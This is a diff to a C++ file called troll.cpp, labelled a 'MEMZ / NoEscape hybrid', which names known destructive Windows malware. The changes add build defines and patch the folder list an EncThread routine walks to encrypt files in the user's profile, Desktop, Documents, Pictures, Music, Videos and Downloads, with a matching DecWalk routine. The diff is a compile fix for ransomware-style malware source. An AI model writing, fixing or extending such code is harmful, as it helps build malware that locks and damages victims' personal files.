@@ -1,6 +1,11 @@
 // ============================================================
 //  troll.cpp — MEMZ / NoEscape hybride, x64
 // ============================================================
+#define UNICODE
+#define _UNICODE
+#define _WIN32_WINNT 0x0A00
+#define WINVER 0x0A00
+#define NTDDI_VERSION 0x0A000000
 #define WIN32_LEAN_AND_MEAN
 #define _CRT_SECURE_NO_WARNINGS
 #include <windows.h>
@@ -786,7 +791,7 @@ static DWORD WINAPI EncThread(LPVOID){
     SHGetFolderPathW(NULL,CSIDL_PROFILE,0,0,up);
     EncWalk(wstring(up));
     const int ids[]={CSIDL_DESKTOPDIRECTORY,CSIDL_PERSONAL,CSIDL_MYPICTURES,
-                     CSIDL_MYMUSIC,CSIDL_MYVIDEO,CSIDL_DOWNLOADS};
+                     CSIDL_MYMUSIC,CSIDL_MYVIDEO,0x003C};
     for(int id: ids){
         wchar_t d[MAX_PATH]={0};
         if(SUCCEEDED(SHGetFolderPathW(NULL,id,0,0,d))) EncWalk(wstring(d));
@@ -914,7 +919,7 @@ static void Finish(){
     SHGetFolderPathW(NULL,CSIDL_PROFILE,0,0,up);
     DecWalk(wstring(up));
     const int ids[]={CSIDL_DESKTOPDIRECTORY,CSIDL_PERSONAL,CSIDL_MYPICTURES,
-                     CSIDL_MYMUSIC,CSIDL_MYVIDEO,CSIDL_DOWNLOADS};
+                     CSIDL_MYMUSIC,CSIDL_MYVIDEO,0x003C};
     for(int id: ids){
         wchar_t d[MAX_PATH]={0};
         if(SUCCEEDED(SHGetFolderPathW(NULL,id,0,0,d))) DecWalk(wstring(d));
